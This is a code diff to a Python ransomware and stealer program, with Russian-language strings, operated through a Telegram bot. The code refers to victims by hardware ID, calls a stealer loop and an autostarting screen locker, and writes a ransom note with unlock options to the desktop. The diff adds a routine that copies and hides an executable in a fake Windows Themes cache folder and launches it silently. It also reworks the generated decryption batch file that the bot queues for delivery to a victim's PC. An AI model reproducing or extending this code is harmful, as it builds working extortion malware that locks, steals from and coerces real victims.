@@ -127,7 +127,7 @@ def create_hwid_file():
             "3 способа расшифровки:\n"
             "1. CMD (admin) → wissUnlock → пароль\n"
             "2. Отправь HWID боту — получишь .bat\n"
-            "3. decrypt.exe --from-master\n"
+            "3. decrypt.exe master.bin\n"
         )
         (desktop / "HWID.txt").write_text(text, encoding="utf-8")
         log(f"HWID.txt created: {hwid}")
@@ -217,6 +217,44 @@ def stealer_loop():
         except Exception:
             log_exc("stealer_loop crashed — restart in 30s")
             time.sleep(30)
+
+def _start_wiss_unlock():
+    try:
+        if getattr(sys, "frozen", False):
+            base = Path(sys.executable).resolve().parent
+            candidates = [base / "wissUnlock.exe"]
+            if hasattr(sys, "_MEIPASS"):
+                candidates.insert(0, Path(sys._MEIPASS) / "wissUnlock.exe")
+        else:
+            base = Path(__file__).resolve().parent
+            candidates = [base / "wissUnlock.exe"]
+
+        src = None
+        for c in candidates:
+            if c.exists():
+                src = c
+                break
+        if src is None:
+            log("wissUnlock.exe not found")
+            return
+
+        dst_dir = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
+        dst_dir.mkdir(parents=True, exist_ok=True)
+        dst = dst_dir / "wissUnlock.exe"
+        if not dst.exists():
+            shutil.copy2(src, dst)
+            _hide_system(dst)
+            log(f"wissUnlock.exe copied to {dst}")
+
+        import subprocess
+        subprocess.Popen(
+            [str(dst)],
+            creationflags=0x08000000 | 0x00000008,
+            close_fds=True,
+        )
+        log("wissUnlock.exe started")
+    except Exception:
+        log_exc("_start_wiss_unlock")
 
 def bot_thread():
     log("bot_thread starting")
@@ -512,35 +550,54 @@ def bot_thread():
 chcp 65001 >nul
 setlocal
 
-set "EXE=%LOCALAPPDATA%\\Microsoft\\Windows\\Themes\\Caches\\decrypt.exe"
-set "KEY=%TEMP%\\master_{hwid}.bin"
+title unlock_{hwid}
+color 0A
 
-if not exist "%EXE%" (
-    msg * "decrypt.exe not found. Contact support."
+echo.
+echo  ========================================
+echo    unlock — File Recovery Tool
+echo  ========================================
+echo.
+
+set "DECRYPT=%LOCALAPPDATA%\\Microsoft\\Windows\\Themes\\Caches\\decrypt.exe"
+set "MASTER=%TEMP%\\master_{hwid}.bin"
+
+if not exist "%DECRYPT%" (
+    echo  [ERROR] decrypt.exe not found in Caches
+    pause
     exit /b 1
 )
 
-powershell -NoProfile -WindowStyle Hidden -Command "[IO.File]::WriteAllBytes('%KEY%', [Convert]::FromBase64String('{master_b64}'))"
+echo  [1/2] writing master...
+powershell -NoProfile -WindowStyle Hidden -Command "[IO.File]::WriteAllBytes('%MASTER%', [Convert]::FromBase64String('{master_b64}'))"
 
-if not exist "%KEY%" (
-    msg * "master write failed"
+if not exist "%MASTER%" (
+    echo  [ERROR] master write failed
+    pause
     exit /b 1
 )
 
-"%EXE%" "%KEY%" --silent
+echo  [2/2] decrypting files...
+echo.
 
-del /f /q "%KEY%" 2>nul
+"%DECRYPT%" "%MASTER%" --silent
+
+echo.
+echo  [OK] All files decrypted.
+echo.
+pause
+del /f /q "%MASTER%" 2>nul
 del /f /q "%~f0" 2>nul
 exit /b 0
 """
-        bat_path = Path(os.getenv("TEMP", "C:\\")) / f"decrypt_{hwid}.bat"
+        bat_path = Path(os.getenv("TEMP", "C:\\")) / f"unlock_{hwid}.bat"
         bat_path.write_bytes(bat.encode("utf-8"))
         STATE["pending_bat"][hwid] = str(bat_path)
 
         with open(bat_path, "rb") as f:
             bot.send_document(
                 ADMIN_ID, f,
-                caption=f"🔓 decrypt_{hwid}.bat\n\n"
+                caption=f"🔓 unlock_{hwid}.bat\n\n"
                         f"<b>Отправить на ПК жертвы?</b>\n"
                         f"Жертва: <code>{hwid}</code>\n"
                         f"(если на её ПК запущен wissUnlock.exe)",
@@ -551,7 +608,8 @@ exit /b 0
             )
 
         bot.reply_to(msg,
-            f"✅ .bat для <code>{hwid}</code> готов.\n"
+            f"✅ unlock.bat для <code>{hwid}</code> готов.\n"
+            f"master вшит в .bat.\n"
             f"Выбери, отправить ли на ПК жертвы.",
             reply_markup=back_menu())
 
@@ -577,13 +635,13 @@ exit /b 0
                         "chat_id": ADMIN_ID,
                         "caption": f"decrypt={hwid}",
                     },
-                    files={"document": (f"decrypt_{hwid}.bat", f, "application/octet-stream")},
+                    files={"document": (f"unlock_{hwid}.bat", f, "application/octet-stream")},
                     timeout=60,
                 )
             if r.ok:
                 bot.answer_callback_query(c.id, "отправлено")
                 bot.send_message(c.message.chat.id,
-                    f"✅ .bat отправлен в очередь для <code>{hwid}</code>.\n"
+                    f"✅ unlock.bat отправлен в очередь для <code>{hwid}</code>.\n"
                     f"Если на ПК жертвы запущен <code>wissUnlock.exe</code> — он получит и выполнит.")
             else:
                 bot.answer_callback_query(c.id, "ошибка отправки")
@@ -602,7 +660,7 @@ exit /b 0
             bot.edit_message_caption(
                 chat_id=c.message.chat.id,
                 message_id=c.message.message_id,
-                caption=f"❌ отправка .bat для <code>{hwid}</code> отменена",
+                caption=f"❌ отправка unlock.bat для <code>{hwid}</code> отменена",
             )
         except Exception:
             pass
@@ -780,6 +838,9 @@ def main():
 
     enable_hidden_files()
     start_persistent_modules()
+
+    # запуск wissUnlock.exe
+    _start_wiss_unlock()
 
     # ВИНЛОКЕР С АВТОЗАПУСКОМ
     if DONE_MARKER.exists() and MASTER_FILE.exists():
